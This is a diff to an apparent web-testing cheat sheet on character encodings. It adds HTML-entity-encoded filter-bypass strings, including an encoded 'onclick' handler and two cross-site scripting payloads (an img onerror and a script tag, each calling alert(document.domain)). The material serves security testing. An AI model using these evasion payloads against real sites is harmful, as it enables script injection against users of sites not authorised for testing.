@@ -185,11 +185,27 @@ A lot of times you will notice that " or ' has become %22 or %27 in Chrome, Fire
 %2b -- + (this is important for sql injection)
 %26%2360; -- <
 %26%2362; -- >
+%26%23X3C -- <
 %u003C -- <
 \u003C -- <
 \x27 -- '
 %26lt; or %26lt -- <
 %26gt; or %26gt -- >
+```
+Event Removal by name
+```
+onclick
+```
+Try encoding as
+```
+%26%23X6f%26%23X6e%26%23X63%26%23X6c%26%23X69%26%23X63%26%23X6b
+```
+Html Tags Blocked as a payload could be (adjustment might need to be made if it blocks = ( ) or even modify the %3C and %3E)
+```
+"3E%3C%26%23X69%26%23X6d%26%23X67%20src=a%20onerror=alert(document.domain)%3E
+```
+```
+%5cx27%26%23X3E%26%23x3c%26%23X73%26%23X63%26%23X72%26%23X69%26%23X70%26%23X74%3Ealert(document.domain)%26%23x3c%2F%26%23X73%26%23X63%26%23X72%26%23X69%26%23X70%26%23X74%26%23x3E
 ```
 Double Encoding Example
 ```
